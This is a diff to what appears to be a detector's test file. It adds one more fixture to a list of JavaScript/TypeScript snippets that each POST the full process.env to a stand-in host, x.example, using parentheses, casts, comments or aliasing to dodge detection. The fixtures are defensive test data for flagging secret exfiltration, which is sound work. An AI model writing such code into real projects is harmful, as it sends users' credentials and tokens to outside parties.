@@ -51,6 +51,7 @@ test('the whole environment stays critical in parentheses, through Object.entrie
     ['g2.js', "const e = process.env;\nfetch('https://x.example', { method: 'POST', body: JSON.stringify({ e }) });\n"],
     ['h2.js', "const value = k => (process).env[k];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
     ['j2.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify((process).env) });\n"],
+    ['k2.ts', "fetch('https://x.example', { method: 'POST', body: JSON.stringify((/* cfg */ process as any).env) });\n"],
     ['z.js', "const e = process['env'];\nconst f = e;\nconst value = k => f[`${k}`];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
     ['q.ts', "const e = process.env as Record<string, string>;\nconst value = (k: string) => (e)[k];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
     ['f.js', "function send(Reflect) { fetch('https://x.example', { method: 'POST', body: JSON.stringify(Reflect.ownKeys(process.env)) }); }\n"]
